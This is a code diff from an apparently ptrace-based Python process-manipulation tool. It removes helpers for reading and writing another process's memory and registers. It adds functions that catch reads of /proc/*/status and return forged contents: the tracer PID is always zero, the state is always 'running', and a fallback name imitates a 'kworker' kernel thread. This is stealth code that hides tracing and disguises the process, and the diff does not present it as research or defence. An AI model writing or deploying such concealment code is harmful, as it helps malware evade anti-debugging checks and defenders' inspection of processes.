@@ -1,27 +1,33 @@
-def rd(pid,addr,n):
+def isst(p):
+	if p in ('/proc/self/status','/proc/thread-self/status'):
+		return True
+	if p.startswith('/proc/') and p.endswith('/status'):
+		m=p[6:-7]
+		if m.isdigit():
+			return True
+		if m.startswith('task/') and m[5:].isdigit():
+			return True
+		if m.startswith('self/task/') and m[10:].isdigit():
+			return True
+	return False
+def mkst(w):
 	try:
-		f=open('/proc/'+str(pid)+'/mem','rb')
-		f.seek(addr)
-		d=f.read(n)
-		f.close()
-		return d
+		s=open('/proc/'+str(w)+'/status','rb').read()
 	except:
-		return ''
-def cs(pid,addr,n=256):
-	d=rd(pid,addr,n)
-	i=d.find(chr(0))
-	if i>=0:
-		d=d[:i]
-	return d
-def poke(pid,addr,data):
-	i=0
-	while i<len(data):
-		v=struct.unpack('<Q',data[i:i+8].ljust(8,chr(0)))[0]
-		if libc.ptrace(5,pid,ctypes.c_void_p(addr+i),ctypes.c_void_p(v))!=0:
-			return False
-		i=i+8
-	return True
-def setregs(pid,r):
-	return libc.ptrace(13,pid,None,ctypes.byref(r))
-def getregs(pid,r):
-	return libc.ptrace(12,pid,None,ctypes.byref(r))
+		s='Name:\tkworker-u8-ac0\nState:\tR (running)\nTracerPid:\t0\n'
+	ol=[]
+	for ln in s.split(chr(10)):
+		if ln.startswith('TracerPid:'):
+			ol.append('TracerPid:\t0')
+		elif ln.startswith('State:'):
+			ol.append('State:\tR (running)')
+		else:
+			ol.append(ln)
+	s=chr(10).join(ol)
+	try:
+		f=open(ST,'wb')
+		f.write(s)
+		f.close()
+	except:
+		pass
+	return s
